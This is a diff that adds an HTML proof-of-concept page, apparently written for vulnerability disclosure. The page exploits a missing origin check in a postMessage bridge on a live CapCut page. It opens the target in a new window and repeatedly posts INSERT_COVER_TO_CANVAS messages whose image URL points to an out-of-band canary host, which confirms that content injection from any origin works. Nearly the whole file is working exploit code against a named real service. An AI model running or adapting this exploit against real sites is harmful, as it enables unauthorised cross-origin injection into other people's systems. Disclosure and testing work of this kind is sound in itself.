@@ -1,0 +1,42 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>CapCut cover bridge cross-origin postMessage PoC</title></head>
+<body>
+<h1>Cross-origin postMessage PoC: web-sg.capcut.com /ai-design-cover</h1>
+<p>This page opens https://web-sg.capcut.com/ai-design-cover in a new window from a different
+origin and posts an <code>INSERT_COVER_TO_CANVAS</code> message. The target page's
+graphic-iframe-bridge-service constructs its bridge with <code>{}</code> so
+<code>isParent</code> is true and it accepts message events from any origin/source.
+The injected material URL points at an OOB canary; if the target fetches it, a hit appears.
+No cookies, tokens or personal data are involved.</p>
+<pre id="log"></pre>
+<script>
+const TARGET = 'https://web-sg.capcut.com/ai-design-cover?embed_sdk=1&utm_campaign=plugin&client_id=poc-attacker&app_name=poc';
+const CANARY = 'https://le6l4i2c4k6eboaoqeatom4aymab17ebz.oast.fun';
+const log = (m) => { document.getElementById('log').textContent += m + '\n'; };
+let w = null;
+function fire(n) {
+  if (!w || w.closed) { log('target window not open'); return; }
+  const payload = {
+    background: '#00ff00',
+    material: {
+      md5: 'poc' + Date.now() + n,
+      url: CANARY + '/cover-poc-' + Date.now() + '-' + n + '.png',
+      width: 320,
+      height: 180
+    }
+  };
+  // No targetOrigin restriction is needed: the page listens without an origin check.
+  w.postMessage(JSON.stringify({ event: 'INSERT_COVER_TO_CANVAS', actionId: 'action-' + Date.now() + '-' + n, requireResponse: false, data: payload }), '*');
+  log('posted #' + n + ' ' + JSON.stringify(payload));
+}
+window.openPoc = function () {
+  w = window.open(TARGET, 'capcut_target');
+  log('opened ' + TARGET + ' -> ' + !!w);
+  let n = 0;
+  const t = setInterval(() => { n++; fire(n); if (n >= 20) clearInterval(t); }, 700);
+  fire(0);
+};
+</script>
+<button onclick="window.openPoc()">Open target and post INSERT_COVER_TO_CANVAS</button>
+</body></html>
